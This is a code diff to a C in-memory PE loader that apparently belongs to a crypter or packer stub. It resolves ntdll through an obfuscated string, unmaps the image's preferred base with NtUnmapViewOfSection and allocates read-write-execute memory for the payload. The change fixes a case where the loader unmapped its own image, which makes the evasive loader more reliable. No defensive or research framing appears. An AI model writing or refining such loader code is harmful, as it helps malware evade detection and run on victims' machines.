@@ -622,13 +622,22 @@ void PELoader(char* data, DWORD datasize) {
     if (!ntHeaderRaw) { log("[-] Invalid PE"); return; }
     IMAGE_NT_HEADERS* ntHeader = (IMAGE_NT_HEADERS*)ntHeaderRaw;
     LPVOID preferAddr = (LPVOID)ntHeader->OptionalHeader.ImageBase;
-    char ntdll_[32];
-    deobf(s_ntdll, ntdll_, sizeof(ntdll_));
-    HMODULE ntdll = GetModuleHandleA(ntdll_);
-    if (ntdll) {
-        typedef NTSTATUS (NTAPI *NtUnmapViewOfSection_t)(HANDLE, PVOID);
-        NtUnmapViewOfSection_t NtUnmap = (NtUnmapViewOfSection_t)GetProcAddress(ntdll, "NtUnmapViewOfSection");
-        if (NtUnmap) NtUnmap(NtCurrentProcess(), preferAddr);
+    // Never unmap our own image: without ASLR the loader itself sits at
+    // the stub's preferred base and unmapping it is suicide. Let the
+    // VirtualAlloc below fail and fall back to a system-chosen base.
+    HMODULE selfBase = NULL;
+    GetModuleHandleExW(GET_MODULE_HANDLE_EX_FLAG_FROM_ADDRESS |
+                           GET_MODULE_HANDLE_EX_FLAG_UNCHANGED_REFCOUNT,
+                       (LPCWSTR)&PELoader, &selfBase);
+    if (!selfBase || (ULONG_PTR)preferAddr != (ULONG_PTR)selfBase) {
+        char ntdll_[32];
+        deobf(s_ntdll, ntdll_, sizeof(ntdll_));
+        HMODULE ntdll = GetModuleHandleA(ntdll_);
+        if (ntdll) {
+            typedef NTSTATUS (NTAPI *NtUnmapViewOfSection_t)(HANDLE, PVOID);
+            NtUnmapViewOfSection_t NtUnmap = (NtUnmapViewOfSection_t)GetProcAddress(ntdll, "NtUnmapViewOfSection");
+            if (NtUnmap) NtUnmap(NtCurrentProcess(), preferAddr);
+        }
     }
     DWORD allocSize = ntHeader->OptionalHeader.SizeOfImage;
     BYTE* pImageBase = (BYTE*)VirtualAlloc(preferAddr, allocSize, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
